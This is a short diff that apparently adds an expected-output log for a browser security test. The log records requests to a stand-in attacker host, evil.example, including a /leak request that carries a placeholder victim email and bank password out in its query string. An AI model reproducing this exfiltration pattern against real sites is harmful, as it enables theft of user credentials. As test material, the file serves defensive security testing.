@@ -1,0 +1,5 @@
+GET evil.example /evilA2.html
+GET evil.example /form.js
+LEAK on evil.example: A=http://evil.example/evilA2.html user=victim@example.com pw=S3CRET-BANK-PW
+GET evil.example /leak?A=http%3A%2F%2Fevil.example%2FevilA2.html%20user%3Dvictim%40example.com%20pw%3DS3CRET-BANK-PW
+GET victim.localhost /slow?t=12
